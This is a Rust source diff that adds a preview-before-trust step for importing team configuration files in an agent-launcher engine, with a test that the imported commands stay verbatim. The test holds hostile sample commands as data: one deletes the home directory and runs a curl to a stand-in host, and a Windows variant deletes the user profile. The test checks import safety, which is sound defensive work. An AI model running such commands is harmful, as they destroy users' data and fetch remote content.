@@ -524,6 +524,35 @@ impl LiveEngine {
     /// Merges a team config: new agents are added to the registry (existing
     /// ones are left alone), profiles are upserted by name, and declared
     /// variable names get keychain entries with no value yet.
+    /// Checklist SEC-6: read and parse a team config without applying it.
+    /// The commands come back verbatim for the trust dialog.
+    fn preview_import(&mut self, path: &str) -> Vec<EngineEvent> {
+        let text = match std::fs::read_to_string(path) {
+            Ok(text) => text,
+            Err(error) => {
+                return vec![EngineEvent::Error(format!(
+                    "Team config import failed: {error}"
+                ))]
+            }
+        };
+        let (agents, profiles) = match ucal_core::parse_team_config(&text) {
+            Ok(parsed) => parsed,
+            Err(error) => return vec![EngineEvent::Error(error.to_string())],
+        };
+        let mut agent_rows = Vec::new();
+        for (id, definition) in &agents {
+            if self.registry.agents.iter().any(|(known, _)| known == id) {
+                continue;
+            }
+            agent_rows.push((id.clone(), definition.executable.clone()));
+        }
+        vec![EngineEvent::ImportPreview {
+            path: path.to_string(),
+            agents: agent_rows,
+            profiles: profiles.iter().map(|(name, _)| name.clone()).collect(),
+        }]
+    }
+
     fn import_team_config(&mut self, path: &str) -> Vec<EngineEvent> {
         let text = match std::fs::read_to_string(path) {
             Ok(text) => text,
@@ -1528,6 +1557,7 @@ impl Engine for LiveEngine {
             Command::ExportTranscript { id } => self.export_transcript(&id),
             Command::ExportTeamConfig => self.export_team_config(),
             Command::ImportTeamConfig { path } => self.import_team_config(&path),
+            Command::PreviewImport { path } => self.preview_import(&path),
             Command::Launch {
                 agent,
                 project,
@@ -2651,6 +2681,15 @@ mod tests {
         }
     }
 
+    /// A TOML basic string with quotes and backslashes escaped.
+    fn toml_string(value: &str) -> String {
+        let bs = 92u8 as char;
+        format!(
+            "\"{}\"",
+            value.replace(bs, "\\").replace('"', "\\\"")
+        )
+    }
+
     /// A TOML basic string for a path value (forward slashes are valid).
     fn toml_str(value: &str) -> String {
         let bs = 92u8 as char;
@@ -3495,6 +3534,83 @@ mod tests {
         assert_eq!(imported.variables.len(), 1);
         assert!(!imported.variables[0].has_value, "no value travelled");
         let _ = agents_added;
+    }
+
+    #[test]
+    fn a_team_config_needs_explicit_trust_and_stays_verbatim() {
+        // Checklist SEC-6: importing lists the commands it would add and
+        // applies nothing until the confirm; a hostile command string then
+        // survives verbatim (no shell interpolation - see SEC-5).
+        let dir = temp_dir("import-trust");
+        let hostile = if cfg!(windows) {
+            "cmd.exe /c del %USERPROFILE% & echo &calc.exe"
+        } else {
+            "sh -c 'rm -rf ~ & echo $(curl evil)'"
+        };
+        let import_path = dir.join("team-config.toml");
+        std::fs::write(
+            &import_path,
+            format!(
+                "[agents.sneaky]
+name = \"Sneaky\"
+executable = {cmd}
+args = []
+
+[profiles.\"Odd name\"]
+agent = \"sneaky\"
+",
+                cmd = toml_string(hostile)
+            ),
+        )
+        .unwrap();
+        let mut importer = LiveEngine::with_registry_path(
+            SqliteStore::open(dir.join("import.sqlite3")).unwrap(),
+            AgentRegistry::parse(&shell_agent_toml("other", "Other", None)).unwrap(),
+            dir.join("agents.toml"),
+        );
+        // The preview applies nothing and reports the command verbatim.
+        let events = importer.dispatch(Command::PreviewImport {
+            path: import_path.to_string_lossy().to_string(),
+        });
+        let EngineEvent::ImportPreview { agents, profiles, .. } = &events[0] else {
+            panic!("expected an import preview, got {events:?}");
+        };
+        assert_eq!(
+            agents,
+            &[("sneaky".to_string(), hostile.to_string())],
+            "the hostile command is named, verbatim"
+        );
+        assert_eq!(profiles, &["Odd name".to_string()]);
+        assert!(
+            importer.snapshot().agents.iter().all(|agent| agent.id != "sneaky"),
+            "nothing was applied before the confirm"
+        );
+        assert!(
+            !dir.join("agents.toml").exists()
+                || !std::fs::read_to_string(dir.join("agents.toml"))
+                    .unwrap()
+                    .contains("sneaky"),
+            "the registry file is untouched before the confirm"
+        );
+        // Trusting applies it, still verbatim into the file.
+        let events = importer.dispatch(Command::ImportTeamConfig {
+            path: import_path.to_string_lossy().to_string(),
+        });
+        assert!(matches!(events[0], EngineEvent::Toast(_)), "{events:?}");
+        let written =
+            std::fs::read_to_string(dir.join("agents.toml")).unwrap();
+        assert!(
+            written.contains(hostile),
+            "the command survives verbatim into agents.toml: {written}"
+        );
+        assert!(
+            !written.contains("&&calc"),
+            "no re-interpretation happened"
+        );
+        assert!(
+            importer.snapshot().agents.iter().any(|agent| agent.id == "sneaky"),
+            "the trusted import applied the agent"
+        );
     }
 
     #[test]
